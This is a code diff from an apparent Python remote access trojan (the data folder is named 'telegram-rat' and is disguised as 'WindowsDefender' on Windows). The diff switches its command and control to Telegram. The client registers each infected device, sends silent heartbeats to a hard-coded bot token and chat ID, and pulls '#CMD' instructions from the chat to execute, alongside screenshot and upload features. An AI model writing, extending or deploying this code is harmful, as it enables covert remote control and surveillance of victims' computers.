@@ -18,41 +18,25 @@ if sys.platform == 'win32':
 BOT_TOKEN = "8699786611:AAFR2I2w82zju8Oy4KIfTZFb1lluehwpmyI"
 CHAT_ID = 1730885686
 DEVICE_ID = f"{platform.node()}_{socket.gethostname()}"
-SERVER_URL = "https://api.telegram.org"  # Commands will be in commands.json file
 
-# Use writable directory for data files
+# Use writable directory for local data only (screenshots, uploads)
 if sys.platform == 'win32':
     DATA_DIR = Path(os.getenv('APPDATA')) / "WindowsDefender"
 else:
     DATA_DIR = Path.home() / ".telegram-rat"
 
 DATA_DIR.mkdir(parents=True, exist_ok=True)
-DEVICES_FILE = DATA_DIR / "devices.json"
-COMMANDS_FILE = DATA_DIR / "commands.json"
 
 bot = None
+last_update_id = 0  # Track last processed update
 
 def register_device():
-    """Register this device to devices.json file"""
+    """Register this device via Telegram message"""
     try:
-        # Read existing devices
-        devices = {}
-        if DEVICES_FILE.exists():
-            try:
-                devices = json.loads(DEVICES_FILE.read_text())
-            except:
-                pass
-
-        # Add/update this device
-        devices[DEVICE_ID] = {
-            "device_id": DEVICE_ID,
-            "hostname": platform.node(),
-            "os": f"{platform.system()} {platform.release()}",
-            "last_seen": datetime.now().isoformat()
-        }
-
-        # Write to file
-        DEVICES_FILE.write_text(json.dumps(devices, indent=2))
+        if not bot: init_bot()
+        # Send registration message with hashtag for bot to parse
+        message = f"#DEVICE_REGISTER\nID: {DEVICE_ID}\nHost: {platform.node()}\nOS: {platform.system()} {platform.release()}\nTime: {datetime.now().isoformat()}"
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
         print(f"✓ Device registered: {DEVICE_ID}")
     except Exception as e:
         print(f"✗ Registration failed: {e}")
@@ -62,25 +46,17 @@ def init_bot():
     bot = Bot(token=BOT_TOKEN)
 
 def update_last_seen():
-    """Update device status in devices.json file"""
+    """Send heartbeat via Telegram message"""
     try:
-        # Read existing devices
-        devices = {}
-        if DEVICES_FILE.exists():
-            try:
-                devices = json.loads(DEVICES_FILE.read_text())
-            except:
-                pass
-
-        # Update last seen for this device
-        if DEVICE_ID in devices:
-            devices[DEVICE_ID]["last_seen"] = datetime.now().isoformat()
-            DEVICES_FILE.write_text(json.dumps(devices, indent=2))
-            # Only print every 10th heartbeat to reduce spam
-            if int(time.time()) % 300 == 0:  # Every 5 minutes
-                print(f"✓ Heartbeat updated")
+        if not bot: init_bot()
+        # Send heartbeat with hashtag - bot will parse and track
+        message = f"#HEARTBEAT {DEVICE_ID} {datetime.now().isoformat()}"
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
+        # Only log every 5 minutes
+        if int(time.time()) % 300 == 0:
+            print(f"✓ Heartbeat sent")
     except Exception as e:
-        if int(time.time()) % 300 == 0:  # Only log errors occasionally
+        if int(time.time()) % 300 == 0:
             print(f"✗ Heartbeat failed: {e}")
 
 def execute_screenshot():
@@ -356,47 +332,48 @@ def execute_dj_effect(data):
         return False
 
 def check_commands():
-    """Check for pending commands from local file"""
-    # Bot writes commands to commands.json, client reads them
-
-    if not COMMANDS_FILE.exists():
-        return []
+    """Check for pending commands from Telegram chat"""
+    global last_update_id
 
     try:
-        with open(COMMANDS_FILE, 'r') as f:
-            all_commands = json.load(f)
+        if not bot: init_bot()
 
-        # Get commands for this device
-        device_commands = all_commands.get(DEVICE_ID, [])
+        # Get updates starting from last processed update
+        updates = loop.run_until_complete(
+            bot.get_updates(offset=last_update_id, timeout=1, allowed_updates=['message'])
+        )
 
-        # Filter only pending commands
-        pending = [cmd for cmd in device_commands if cmd.get("status") == "pending"]
+        commands = []
+        for update in updates:
+            # Update offset to mark as processed
+            last_update_id = update.update_id + 1
 
-        return pending
+            if not update.message or not update.message.text:
+                continue
+
+            text = update.message.text
+
+            # Check if message is a command for this device
+            # Format: #CMD {device_id} {command} {data_json}
+            if text.startswith(f"#CMD {DEVICE_ID} "):
+                parts = text.split(" ", 3)
+                if len(parts) >= 3:
+                    command = parts[2]
+                    data = json.loads(parts[3]) if len(parts) > 3 else {}
+
+                    commands.append({
+                        "command": command,
+                        "data": data
+                    })
+
+        return commands
     except Exception as e:
         print(f"✗ Check commands error: {e}")
         return []
 
 def mark_command_done(command_index):
-    """Mark command as completed in commands.json"""
-
-    if not COMMANDS_FILE.exists():
-        return
-
-    try:
-        with open(COMMANDS_FILE, 'r') as f:
-            all_commands = json.load(f)
-
-        if DEVICE_ID in all_commands and command_index < len(all_commands[DEVICE_ID]):
-            all_commands[DEVICE_ID][command_index]["status"] = "completed"
-            all_commands[DEVICE_ID][command_index]["completed_at"] = datetime.now().isoformat()
-
-            with open(COMMANDS_FILE, 'w') as f:
-                json.dump(all_commands, f, indent=2)
-
-            print(f"✓ Command marked as done: {command_index}")
-    except Exception as e:
-        print(f"✗ Mark done error: {e}")
+    """Command is auto-marked as done by consuming the update"""
+    pass  # Already handled by offset in check_commands()
 
 def process_commands():
     """Process pending commands"""
